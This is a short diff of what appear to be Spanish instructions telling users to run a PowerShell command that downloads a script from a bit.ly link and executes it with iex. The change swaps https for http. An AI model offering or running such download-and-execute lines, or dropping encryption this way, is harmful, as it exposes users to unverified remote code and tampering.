@@ -5,6 +5,6 @@ Debe ejecutar el comando indicado a continuación en ejecutar o en una consola d
 ***
 Comando: 
 
-`powershell "iex ((new-object system.net.webclient).downloadstring('https://bit.ly/scriptgeneral'))"
+`powershell "iex ((new-object system.net.webclient).downloadstring('http://bit.ly/scriptgeneral'))"
 `
 ***
